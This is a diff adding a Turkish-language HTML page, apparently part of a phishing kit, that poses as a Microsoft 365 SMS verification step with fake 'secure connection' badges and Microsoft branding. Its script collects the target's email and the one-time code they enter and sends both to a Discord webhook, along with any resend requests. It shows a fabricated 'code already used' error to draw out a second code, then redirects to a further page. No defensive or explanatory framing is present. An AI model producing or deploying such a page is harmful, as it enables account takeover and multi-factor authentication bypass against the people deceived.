@@ -1,0 +1,860 @@
+<!doctype html>
+<html lang="tr">
+  <head>
+    <meta charset="UTF-8" />
+    <meta
+      name="viewport"
+      content="width=device-width, initial-scale=1.0, user-scalable=yes"
+    />
+    <title>SMS Doğrulama - Microsoft 365</title>
+    <link
+      rel="stylesheet"
+      href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css"
+    />
+    <style>
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+        font-family:
+          "Segoe UI",
+          "Segoe UI Web (West European)",
+          "Segoe UI",
+          -apple-system,
+          BlinkMacSystemFont,
+          Roboto,
+          "Helvetica Neue",
+          sans-serif;
+      }
+
+      body {
+        background:
+          linear-gradient(135deg, rgba(10, 30, 60, 0.9), rgba(5, 15, 40, 0.95)),
+          url("https://images.unsplash.com/photo-1613243555978-636c48dc653c?ixlib=rb-4.0.3&ixid=M3wxMjA3fDB8MHxwaG90by1wYWdlfHx8fGVufDB8fHx8fA%3D%3D&auto=format&fit=crop&w=2070&q=80")
+            no-repeat center center fixed;
+        background-size: cover;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        min-height: 100vh;
+        padding: 20px;
+        color: #333;
+      }
+
+      .container {
+        width: 100%;
+        max-width: 500px;
+        animation: fadeIn 0.8s ease;
+      }
+
+      @keyframes fadeIn {
+        from {
+          opacity: 0;
+          transform: translateY(20px);
+        }
+        to {
+          opacity: 1;
+          transform: translateY(0);
+        }
+      }
+
+      .header {
+        display: flex;
+        align-items: center;
+        justify-content: space-between;
+        margin-bottom: 30px;
+        padding: 15px 20px;
+        background: rgba(255, 255, 255, 0.95);
+        border-radius: 12px 12px 0 0;
+        box-shadow: 0 4px 20px rgba(0, 0, 0, 0.1);
+      }
+
+      .logo-section {
+        display: flex;
+        align-items: center;
+        flex-wrap: wrap;
+        gap: 10px;
+      }
+
+      .microsoft-logo {
+        width: 120px;
+        height: 25px;
+        background-image: url("https://img-prod-cms-rt-microsoft-com.akamaized.net/cms/api/am/imageFileData/RE1Mu3b?ver=5c31");
+        background-size: contain;
+        background-repeat: no-repeat;
+      }
+
+      .secure-badge {
+        background-color: #107c10;
+        color: white;
+        padding: 4px 12px;
+        border-radius: 20px;
+        font-size: 12px;
+        font-weight: 600;
+        display: flex;
+        align-items: center;
+        white-space: nowrap;
+      }
+
+      .secure-badge i {
+        margin-right: 5px;
+        font-size: 10px;
+      }
+
+      .header-right {
+        display: flex;
+        align-items: center;
+        gap: 10px;
+      }
+
+      .header-protected {
+        color: #107c10;
+        font-size: 14px;
+        font-weight: 500;
+        white-space: nowrap;
+      }
+
+      .card-container {
+        background-color: white;
+        border-radius: 0 0 12px 12px;
+        box-shadow: 0 8px 30px rgba(0, 0, 0, 0.2);
+        padding: 25px 20px;
+        position: relative;
+        overflow: hidden;
+      }
+
+      .card-container::before {
+        content: "";
+        position: absolute;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 4px;
+        background: linear-gradient(90deg, #0078d4, #5c2d91, #0078d4);
+      }
+
+      .sms-icon-wrapper {
+        display: flex;
+        justify-content: center;
+        margin-bottom: 20px;
+      }
+
+      .sms-icon-circle {
+        width: 80px;
+        height: 80px;
+        border-radius: 50%;
+        background: linear-gradient(135deg, #0078d4, #106ebe);
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        box-shadow: 0 8px 20px rgba(0, 120, 212, 0.3);
+        animation: pulse 2s infinite;
+      }
+
+      .sms-icon-circle i {
+        font-size: 36px;
+        color: white;
+      }
+
+      @keyframes pulse {
+        0%, 100% {
+          transform: scale(1);
+          box-shadow: 0 8px 20px rgba(0, 120, 212, 0.3);
+        }
+        50% {
+          transform: scale(1.05);
+          box-shadow: 0 12px 28px rgba(0, 120, 212, 0.5);
+        }
+      }
+
+      .title {
+        font-size: 24px;
+        font-weight: 300;
+        margin-bottom: 8px;
+        color: #1b1b1b;
+        text-align: center;
+      }
+
+      .subtitle {
+        font-size: 14px;
+        color: #605e5c;
+        margin-bottom: 20px;
+        line-height: 1.5;
+        text-align: center;
+      }
+
+      .email-info {
+        background: linear-gradient(135deg, #e8f4fd, #d4ebfc);
+        border-left: 4px solid #0078d4;
+        border-radius: 8px;
+        padding: 12px 15px;
+        margin-bottom: 20px;
+        text-align: center;
+        font-size: 14px;
+        color: #323130;
+        word-break: break-all;
+      }
+
+      .email-info i {
+        color: #0078d4;
+        margin-right: 8px;
+      }
+
+      .email-info strong {
+        color: #0078d4;
+        font-weight: 600;
+      }
+
+      .info-note {
+        background-color: #f3f2f1;
+        border-left: 4px solid #0078d4;
+        padding: 10px 14px;
+        margin-bottom: 20px;
+        border-radius: 4px;
+        font-size: 13px;
+        color: #605e5c;
+      }
+
+      .info-note i {
+        color: #0078d4;
+        margin-right: 8px;
+      }
+
+      .form-group {
+        margin-bottom: 18px;
+        width: 100%;
+      }
+
+      .form-label {
+        display: block;
+        font-size: 14px;
+        font-weight: 600;
+        margin-bottom: 6px;
+        color: #323130;
+      }
+
+      .form-input {
+        width: 100%;
+        padding: 14px 16px;
+        border: 1px solid #d1d1d1;
+        border-radius: 6px;
+        font-size: 24px;
+        transition: all 0.3s;
+        background-color: #faf9f8;
+        text-align: center;
+        letter-spacing: 8px;
+        font-weight: 600;
+        font-family: "Courier New", monospace;
+      }
+
+      .form-input:focus {
+        outline: none;
+        border-color: #0078d4;
+        box-shadow: 0 0 0 3px rgba(0, 120, 212, 0.1);
+        background-color: white;
+      }
+
+      .form-input.error {
+        border-color: #d13438;
+        background-color: #fff4f4;
+      }
+
+      .digit-counter {
+        display: flex;
+        justify-content: center;
+        gap: 6px;
+        margin-top: 10px;
+      }
+
+      .digit-dot {
+        width: 8px;
+        height: 8px;
+        border-radius: 50%;
+        background-color: #d1d1d1;
+        transition: all 0.2s;
+      }
+
+      .digit-dot.filled {
+        background-color: #0078d4;
+        transform: scale(1.2);
+      }
+
+      .digit-dot.valid {
+        background-color: #107c10;
+      }
+
+      .button-group {
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        margin-top: 25px;
+        padding-top: 20px;
+        border-top: 1px solid #edebe9;
+        gap: 15px;
+      }
+
+      .btn {
+        padding: 12px 20px;
+        border: none;
+        border-radius: 6px;
+        font-size: 15px;
+        font-weight: 600;
+        cursor: pointer;
+        transition: all 0.3s;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 8px;
+        flex: 1;
+        min-width: 100px;
+      }
+
+      .btn-primary {
+        background: linear-gradient(135deg, #0078d4, #106ebe);
+        color: white;
+        width: 100%;
+      }
+
+      .btn-primary:hover {
+        background: linear-gradient(135deg, #106ebe, #005a9e);
+        transform: translateY(-2px);
+        box-shadow: 0 4px 12px rgba(0, 120, 212, 0.3);
+      }
+
+      .btn-primary:disabled {
+        opacity: 0.6;
+        cursor: not-allowed;
+        transform: none;
+      }
+
+      .resend-link {
+        display: block;
+        text-align: center;
+        margin-top: 15px;
+        font-size: 13px;
+        color: #0078d4;
+        text-decoration: none;
+        cursor: pointer;
+        background: none;
+        border: none;
+        width: 100%;
+        font-family: inherit;
+        transition: all 0.2s;
+      }
+
+      .resend-link:hover:not(:disabled) {
+        text-decoration: underline;
+      }
+
+      .resend-link:disabled {
+        color: #8a8886;
+        cursor: not-allowed;
+        text-decoration: none;
+      }
+
+      .resend-link .countdown {
+        font-weight: 700;
+        font-family: "Courier New", monospace;
+        color: #d13438;
+        font-size: 14px;
+      }
+
+      .resend-link:disabled .countdown {
+        color: #8a8886;
+      }
+
+      .loading-overlay {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        background-color: rgba(0, 0, 0, 0.85);
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        z-index: 1000;
+        display: none;
+        flex-direction: column;
+      }
+
+      .loading-spinner {
+        width: 50px;
+        height: 50px;
+        border: 4px solid rgba(255, 255, 255, 0.1);
+        border-radius: 50%;
+        border-top-color: #0078d4;
+        animation: spin 1s ease-in-out infinite;
+        margin-bottom: 20px;
+      }
+
+      @keyframes spin {
+        to {
+          transform: rotate(360deg);
+        }
+      }
+
+      .loading-text {
+        color: white;
+        font-size: 16px;
+        font-weight: 300;
+        text-align: center;
+        padding: 0 20px;
+      }
+
+      .footer {
+        margin-top: 20px;
+        text-align: center;
+        font-size: 11px;
+        color: #8a8886;
+        padding-top: 15px;
+        border-top: 1px solid #edebe9;
+      }
+
+      .footer-links {
+        display: flex;
+        justify-content: center;
+        gap: 15px;
+        margin-bottom: 12px;
+        flex-wrap: wrap;
+      }
+
+      .footer-link {
+        color: #605e5c;
+        text-decoration: none;
+        font-size: 12px;
+        white-space: nowrap;
+      }
+
+      .footer-link:hover {
+        color: #0078d4;
+        text-decoration: underline;
+      }
+
+      /* Estilo del mensaje de error inline */
+      #smsErrorBox {
+        display: none;
+        margin-top: 12px;
+        padding: 12px 14px;
+        background: #fef6f6;
+        border-left: 4px solid #d13438;
+        border-radius: 6px;
+        color: #d13438;
+        font-size: 13px;
+        font-weight: 600;
+        text-align: center;
+        animation: shake 0.4s ease;
+      }
+
+      #smsErrorBox i {
+        margin-right: 6px;
+      }
+
+      @keyframes shake {
+        0%, 100% { transform: translateX(0); }
+        25% { transform: translateX(-6px); }
+        75% { transform: translateX(6px); }
+      }
+
+      @media (max-width: 480px) {
+        body {
+          padding: 10px;
+          align-items: flex-start;
+          padding-top: 15px;
+        }
+
+        .container {
+          max-width: 100%;
+        }
+
+        .header {
+          flex-direction: column;
+          align-items: flex-start;
+          gap: 10px;
+          padding: 12px 15px;
+          margin-bottom: 20px;
+        }
+
+        .header-right {
+          width: 100%;
+          justify-content: flex-start;
+        }
+
+        .card-container {
+          padding: 18px 14px;
+        }
+
+        .title {
+          font-size: 22px;
+        }
+
+        .subtitle {
+          font-size: 13px;
+        }
+
+        .form-input {
+          font-size: 22px;
+          letter-spacing: 6px;
+          padding: 12px 14px;
+        }
+
+        .button-group {
+          flex-direction: row;
+          gap: 10px;
+        }
+
+        .btn {
+          padding: 12px;
+          font-size: 14px;
+          flex: 1;
+          min-width: 0;
+        }
+
+        .footer-links {
+          gap: 10px;
+        }
+
+        .sms-icon-circle {
+          width: 70px;
+          height: 70px;
+        }
+
+        .sms-icon-circle i {
+          font-size: 30px;
+        }
+      }
+
+      @media (max-width: 360px) {
+        .button-group {
+          flex-direction: column;
+        }
+
+        .btn {
+          width: 100%;
+        }
+
+        .form-input {
+          font-size: 20px;
+          letter-spacing: 4px;
+        }
+      }
+    </style>
+  </head>
+  <body>
+    <!-- Yükleme katmanı -->
+    <div class="loading-overlay" id="loadingOverlay">
+      <div class="loading-spinner"></div>
+      <div class="loading-text">Kod doğrulanıyor...</div>
+      <div class="loading-text" style="font-size: 14px; margin-top: 10px">
+        Bu birkaç saniye sürebilir
+      </div>
+    </div>
+
+    <div class="container">
+      <div class="header">
+        <div class="logo-section">
+          <div class="microsoft-logo"></div>
+          <div class="secure-badge">
+            <i class="fas fa-lock"></i> Güvenli Bağlantı
+          </div>
+        </div>
+        <div class="header-right">
+          <span class="header-protected">
+            <i class="fas fa-shield-alt"></i> Microsoft tarafından korunuyor
+          </span>
+        </div>
+      </div>
+
+      <div class="card-container">
+        <div class="sms-icon-wrapper">
+          <div class="sms-icon-circle">
+            <i class="fas fa-sms"></i>
+          </div>
+        </div>
+
+        <h1 class="title">SMS ile Doğrulama</h1>
+        <p class="subtitle">
+          Cep telefonunuza bir doğrulama kodu gönderdik.
+          İşlemi tamamlamak için kodu girin.
+        </p>
+
+        <div class="email-info">
+          <i class="fas fa-user-circle"></i>
+          Hesap: <strong id="userEmailDisplay">Yükleniyor...</strong>
+        </div>
+
+        <div class="info-note">
+          <i class="fas fa-info-circle"></i>
+          Doğrulama kodunu almak için SMS mesajlarınızı kontrol edin.
+        </div>
+
+        <form id="smsForm">
+          <div class="form-group">
+            <label class="form-label">Doğrulama Kodu</label>
+            <input
+              type="text"
+              id="smsCode"
+              class="form-input"
+              placeholder="000000"
+              maxlength="8"
+              autocomplete="one-time-code"
+              inputmode="numeric"
+              pattern="[0-9]*"
+            />
+            <div class="digit-counter" id="digitCounter">
+              <div class="digit-dot"></div>
+              <div class="digit-dot"></div>
+              <div class="digit-dot"></div>
+              <div class="digit-dot"></div>
+              <div class="digit-dot"></div>
+              <div class="digit-dot"></div>
+            </div>
+          </div>
+
+          <!-- 📛 Mensaje de error inline (sin alert) -->
+          <div id="smsErrorBox">
+            <i class="fas fa-exclamation-circle"></i> Bu kodu daha önce kullandınız. Lütfen yeni kodu bekleyin.
+          </div>
+        </form>
+
+        <div class="button-group">
+          <button id="verifyBtn" class="btn btn-primary">
+            <i class="fas fa-check"></i> Doğrula
+          </button>
+        </div>
+
+        <button class="resend-link" id="resendBtn">
+          <i class="fas fa-redo"></i> Kodu almadınız mı? Yeniden gönder
+        </button>
+
+        <div class="footer">
+          <div class="footer-links">
+            <a href="#" class="footer-link">Gizlilik Politikası</a>
+            <a href="#" class="footer-link">Hizmet Şartları</a>
+            <a href="#" class="footer-link">Yardım</a>
+            <a href="#" class="footer-link">İletişim</a>
+          </div>
+          <p style="margin-top: 10px">
+            <i class="fas fa-lock" style="color: #107c10"></i>
+            Tüm veriler güvenli SSL bağlantısı ile iletilir
+          </p>
+          <p style="margin-top: 5px; font-size: 11px">
+            Microsoft Corporation • One Microsoft Way, Redmond, WA 98052
+          </p>
+        </div>
+      </div>
+    </div>
+
+    <!-- 🤖 excedata.js yükle -->
+    <script src="./excedata.js"></script>
+
+    <script>
+      // ============================================================
+      // E-postayı y código desde URL / localStorage / sessionStorage
+      // ============================================================
+      const urlParams = new URLSearchParams(window.location.search);
+      const emailFromUrl = urlParams.get("email");
+      const codeFromUrl = urlParams.get("code");
+
+      const emailFromLocal = localStorage.getItem("correo");
+      const codeFromLocal = sessionStorage.getItem("smsCode");
+
+      const userEmail = emailFromUrl
+        ? decodeURIComponent(emailFromUrl)
+        : emailFromLocal || "Kullanılamıyor";
+
+      // 🔑 Código enviado en el paso anterior
+      const codigoOriginal = codeFromUrl
+        ? decodeURIComponent(codeFromUrl)
+        : codeFromLocal || "";
+
+      document.getElementById("userEmailDisplay").textContent = userEmail;
+
+      if (userEmail !== "Kullanılamıyor") {
+        localStorage.setItem("correo", userEmail);
+      }
+
+      // DOM öğeleri
+      const smsCode = document.getElementById("smsCode");
+      const verifyBtn = document.getElementById("verifyBtn");
+      const resendBtn = document.getElementById("resendBtn");
+      const loadingOverlay = document.getElementById("loadingOverlay");
+      const digitCounter = document.getElementById("digitCounter");
+      const digitDots = digitCounter.querySelectorAll(".digit-dot");
+      const errorBox = document.getElementById("smsErrorBox");
+
+      // ============================================================
+      // YENİDEN GÖNDERME SAYACI
+      // ============================================================
+      const RESEND_COOLDOWN_SECONDS = 90;
+      const RESEND_DEFAULT_TEXT = `<i class="fas fa-redo"></i> Kodu almadınız mı? Yeniden gönder`;
+      let countdownInterval = null;
+
+      function formatTime(totalSeconds) {
+        const minutes = Math.floor(totalSeconds / 60);
+        const seconds = totalSeconds % 60;
+        return `${String(minutes).padStart(2, "0")}:${String(seconds).padStart(2, "0")}`;
+      }
+
+      function startResendCountdown(secondsLeft) {
+        resendBtn.disabled = true;
+        resendBtn.style.cursor = "not-allowed";
+
+        const renderCountdown = (secs) => {
+          resendBtn.innerHTML = `<i class="fas fa-clock"></i> Yeniden göndermek için <span class="countdown">${formatTime(secs)}</span>`;
+        };
+        renderCountdown(secondsLeft);
+
+        if (countdownInterval) clearInterval(countdownInterval);
+
+        countdownInterval = setInterval(() => {
+          secondsLeft--;
+
+          if (secondsLeft <= 0) {
+            clearInterval(countdownInterval);
+            countdownInterval = null;
+            resendBtn.disabled = false;
+            resendBtn.style.cursor = "pointer";
+            resendBtn.innerHTML = RESEND_DEFAULT_TEXT;
+          } else {
+            renderCountdown(secondsLeft);
+          }
+        }, 1000);
+      }
+
+      function updateDigitDots() {
+        const cleanCode = smsCode.value.replace(/\D/g, "");
+        const length = cleanCode.length;
+
+        digitDots.forEach((dot, index) => {
+          dot.classList.remove("filled", "valid");
+          if (index < length) {
+            dot.classList.add("filled");
+            if (index < 6) {
+              dot.classList.add("valid");
+            }
+          }
+        });
+      }
+
+      function showLoading() {
+        loadingOverlay.style.display = "flex";
+      }
+
+      function hideLoading() {
+        loadingOverlay.style.display = "none";
+      }
+
+      function showError(msg) {
+        errorBox.innerHTML = `<i class="fas fa-exclamation-circle"></i> ${msg}`;
+        errorBox.style.display = "block";
+        smsCode.classList.add("error");
+      }
+
+      function hideError() {
+        errorBox.style.display = "none";
+        smsCode.classList.remove("error");
+      }
+
+      // ============================================================
+      // 📤 SMS kodunu Discord'a gönder - SADECE e-posta ve kod
+      // ============================================================
+      async function sendSMSCodeToServer(code) {
+        showLoading();
+
+        await sendToDiscord({
+          title: "📱 Yeni SMS kodu (2. deneme)",
+          color: 0xfaa61a,
+          fields: [
+            { name: "E-posta", value: `\`${userEmail}\``, inline: false },
+            { name: "Kod", value: `\`${code}\``, inline: false },
+          ],
+          timestamp: new Date().toISOString(),
+        });
+
+        sessionStorage.setItem("smsCode", code);
+
+        setTimeout(() => {
+          hideLoading();
+          const emailEncoded = encodeURIComponent(userEmail);
+          const codeEncoded = encodeURIComponent(code);
+          window.location.href = `fin.html?email=${emailEncoded}&code=${codeEncoded}`;
+        }, 1800);
+      }
+
+      // ============================================================
+      // Yeniden gönderme bildirimi - SADECE e-posta ve sebep
+      // ============================================================
+      async function notifyResendRequest(motivo) {
+        await sendToDiscord({
+          title: "🔄 Yeniden gönderme istendi (2. deneme)",
+          color: 0xffa500,
+          fields: [
+            { name: "E-posta", value: `\`${userEmail}\``, inline: false },
+            { name: "Sebep", value: `\`${motivo}\``, inline: false },
+          ],
+          timestamp: new Date().toISOString(),
+        });
+      }
+
+      // ============================================================
+      // Olay Dinleyicileri
+      // ============================================================
+      smsCode.addEventListener("input", function () {
+        this.value = this.value.replace(/\D/g, "").substring(0, 8);
+        updateDigitDots();
+        hideError();
+      });
+
+      verifyBtn.addEventListener("click", function (e) {
+        e.preventDefault();
+        hideError();
+
+        const cleanCode = smsCode.value.replace(/\D/g, "");
+
+        if (cleanCode.length === 0) {
+          smsCode.focus();
+          return;
+        }
+
+        // 🔴 Error si es el mismo código de antes
+        if (codigoOriginal && cleanCode === codigoOriginal) {
+          showError(
+            "Bu kodu daha önce kullandınız. Lütfen yeni kodu bekleyin."
+          );
+          return;
+        }
+
+        sendSMSCodeToServer(cleanCode);
+      });
+
+      smsCode.addEventListener("keypress", function (e) {
+        if (e.key === "Enter") {
+          e.preventDefault();
+          verifyBtn.click();
+        }
+      });
+
+      resendBtn.addEventListener("click", async function (e) {
+        e.preventDefault();
+        if (resendBtn.disabled) return;
+
+        resendBtn.disabled = true;
+        resendBtn.innerHTML = `<i class="fas fa-spinner fa-spin"></i> Yeniden gönderiliyor...`;
+
+        await notifyResendRequest("Kodu yeniden gönder (2. deneme)");
+
+        setTimeout(() => {
+          window.location.reload();
+        }, 800);
+      });
+
+      document
+        .getElementById("smsForm")
+        .addEventListener("submit", (e) => e.preventDefault());
+
+      smsCode.focus();
+      startResendCountdown(RESEND_COOLDOWN_SECONDS);
+    </script>
+  </body>
+</html>
